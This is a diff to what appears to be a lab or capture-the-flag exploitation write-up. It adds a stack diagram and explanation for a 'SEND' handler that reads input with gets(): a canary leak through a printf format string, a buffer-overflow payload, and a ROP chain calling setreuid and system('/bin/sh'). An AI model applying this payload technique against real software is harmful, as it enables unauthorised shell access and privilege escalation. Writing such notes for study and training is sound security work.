@@ -69,6 +69,24 @@ struct conn {               // global conns[8], stride 0x38
 [0x98] ROP           # from the return address
 ```
 
+### Stack diagram — `SEND` handler frame at `gets(rbp-0x90)`
+
+```
+ high addr ┌────────────────────────┐
+ off 0x98  │ ROP chain               │ ◄── setreuid(1030,1030); system("/bin/sh")
+           ├────────────────────────┤ ◄── return address  (taken when QUIT returns)
+ off 0x90  │ saved RBP      (8)       │ ◄── b"B"*8
+ off 0x88  │ stack canary   (8)       │ ◄── p64(canary)  ← leaked by the SAME SEND's printf %33$p
+           ├────────────────────────┤        (SEND is called twice: once to leak, once to overflow)
+ off 0x00  │ buf (to canary = 136)   │ ◄── b"A"*136   gets() ▲
+ low addr  └────────────────────────┘
+
+payload = b"A"*136 + p64(canary) + b"B"*8 + rop
+```
+
+This is stack ROP, not a function-pointer hijack: `DISCONNECT`'s `disconnect(n)`
+takes an **integer index**, so overwriting it would only give `system(<int>)`.
+
 **ROP** (`main` has no `setreuid` → escalate directly):
 ```
 setreuid(1030,1030)  ;  pop rdi; &"/bin/sh"  ;  system      (0 alignment rets here)
